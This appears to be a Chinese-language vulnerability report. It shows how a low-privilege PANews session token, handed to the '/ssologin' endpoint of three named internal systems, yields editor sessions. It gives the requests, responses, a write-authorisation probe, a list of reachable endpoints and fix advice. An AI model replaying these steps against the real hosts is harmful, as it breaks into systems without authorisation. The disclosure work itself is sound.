@@ -1,0 +1,167 @@
+# PANews 低权会话 → 内部 SSO 换签 → 编辑角色（三系统）
+
+> 所有会话值/邮箱均已脱敏。复现时用自己的低权账号会话替换 `<REDACTED>`。
+
+## 0) 前置：一枚低权 PANews 主站会话
+
+自助邮箱 OTP 注册（PANews 主站）：
+
+1. headful 浏览器打开注册页，正常完成 Cloudflare Turnstile（headless 常失败，需 Xvfb + 真实 Chromium）。
+2. `POST https://universal-api.panewslab.com/auth/security/otp` 发码（自控邮箱收码）
+3. `POST https://universal-api.panewslab.com/auth/security/challenge` 提交 OTP
+4. `POST https://universal-api.panewslab.com/auth/login` → 响应下发会话，其后所有主站请求都带请求头
+   `PA-User-Session: <REDACTED>`
+
+自证低权：
+
+```http
+GET /user HTTP/2
+Host: universal-api.panewslab.com
+PA-User-Session: <REDACTED>
+```
+```http
+HTTP/2 200
+{"username":null,"administrator":null,"email":"<REDACTED>"}
+```
+
+`administrator=null` 是关键——该账号在主站没有任何管理角色。
+
+## 1) 换签：把主站会话当 ?token= 交给内部 SSO
+
+三套内部系统共用同一套语法 `GET /ssologin?token=<PA-User-Session>`。
+
+```http
+GET /ssologin?token=<REDACTED> HTTP/2
+Host: signal.panewslab.com
+```
+```http
+HTTP/2 303
+location: /
+set-cookie: panews_signal_session=<REDACTED>; Max-Age=604800; HttpOnly; Secure; SameSite=Lax
+```
+
+```http
+GET /ssologin?token=<REDACTED> HTTP/2
+Host: panews-newsflash-staging-admin.panews.workers.dev
+```
+```http
+HTTP/2 303
+location: /information
+set-cookie: __Host-nf_user_session=<REDACTED>; Path=/; Max-Age=604800; HttpOnly; Secure; SameSite=Lax
+```
+
+```http
+GET /ssologin?token=<REDACTED> HTTP/2
+Host: panews-data-board.pages.dev
+```
+```http
+HTTP/2 303
+location: /#overview
+set-cookie: __Host-pn_board_session=<REDACTED>; Path=/; Max-Age=604800; HttpOnly; Secure; SameSite=Lax
+```
+
+对照（证明服务端真的在验 token，而不是无条件发会话）：
+
+- `?token=<随机值>` → `303 location:/?sso_error=invalid_token`
+- 无 `token` 参数 → `303 .../?sso_error=missing_token`
+
+## 2) 验角色：换来的不是「游客」而是「编辑」
+
+```http
+GET /api/auth/me HTTP/2
+Host: signal.panewslab.com
+Cookie: panews_signal_session=<REDACTED>
+```
+```http
+HTTP/2 200
+{"id":"<REDACTED>","name":"...","email":"<REDACTED>","role":"编辑"}
+```
+
+```http
+GET /api/v1/auth/session HTTP/2
+Host: panews-newsflash-staging-admin.panews.workers.dev
+Cookie: __Host-nf_user_session=<REDACTED>
+```
+```http
+HTTP/2 200
+{"authenticated":true,"environment":"staging","user":{"role":"editor"}}
+```
+
+```http
+GET /api/v1/auth/session HTTP/2
+Host: panews-data-board.pages.dev
+Cookie: __Host-pn_board_session=<REDACTED>
+```
+```http
+HTTP/2 200
+{"authenticated":true,"user":{"role":"editor"}}
+```
+
+## 3) 判据：区分「有登录态」与「有授权」
+
+读接口返回 200 只能说明会话有效。用「空体写端点」做最低成本授权判据：
+
+```http
+PUT /api/v1/editorial/settings HTTP/2
+Host: panews-newsflash-staging-admin.panews.workers.dev
+Cookie: __Host-nf_user_session=<REDACTED>
+X-NF-CSRF: 1
+Content-Type: application/json
+
+{}
+```
+```http
+HTTP/2 422
+{"error":{"code":"EDITORIAL_INVALID_SETTINGS"}}
+```
+
+同一个请求去掉 Cookie：
+
+```http
+HTTP/2 401
+{"error":{"code":"ADMIN_SESSION_REQUIRED"}}
+```
+
+→ 422（走到 schema 校验层）说明鉴权已通过、只差参数；401 说明未授权。
+这是判断「换签后是否真拿到写授权」的硬判据，不要只看读接口。
+
+同样形态：`POST /api/v1/information/{id}/publication` 空体 → 422 PUBLICATION_COMMAND_INVALID；
+signal `POST /api/material-claims` 空体 → 400 ZodError（无 cookie → 401 unauthenticated）。
+
+## 4) 能力面（实测可读/可写）
+
+| 系统 | 只读面 | 写/命令面 |
+|---|---|---|
+| signal.panewslab.com | /api/auth/me、/api/trends/board（303KB）、/api/materials（115KB） | /api/material-claims（素材认领） |
+| newsflash staging admin | /api/v1/information（内容流水线 58KB）、/api/v1/x/accounts（X 监控账号 135KB）、/api/v1/editorial/settings（AI 判断 prompt 52KB）、/api/v1/editorial/publications（33KB） | editorial/settings、information/{id}/publication（dedup/generation/publication 命令）、事件 feedback |
+| panews-data-board.pages.dev | /api/articles?type=NEWS,NORMAL&take=100（含 metric.views 内部指标） | — |
+
+## 5) 环境边界（必须写清楚，避免夸大）
+
+```http
+GET /api/v1/system HTTP/2
+Host: panews-newsflash-staging-admin.panews.workers.dev
+Cookie: __Host-nf_user_session=<REDACTED>
+```
+```http
+HTTP/2 200
+{"environment":"staging","mode":"review","realPublishEnabled":false}
+```
+
+`publication-settings` 的 `config.environment="dev"`。因此：
+
+- 成立的是「外部任意用户突破内部系统访问控制、取得编辑角色与内部数据/写授权」；
+- 不成立的是「打到生产 www 内容库」——staging 不推送生产，存储型注入未坐实。
+
+## 6) 修法方向
+
+`/ssologin` 不应把「主站会话有效」当作「跨系统已授权」：
+- 校验该账号在该系统的角色/白名单（当前 administrator=null 也放行）；
+- 或改为一次性、短时效、绑定 audience 的 SSO ticket，而不是复用长期会话 token。
+
+## 7) 常见失败原因
+
+- `?sso_error=invalid_token`：主站会话失效/已被撤销，重新登录。
+- 假 200/假 404：本机有系统代理/TUN，必须 `curl --noproxy '*'`。
+- 换签后 role 为 viewer/guest：该实例有角色映射，只可读；不要据此宣称写授权。
+- 只测读接口就下结论：补空体写端点对照（422 vs 401）。
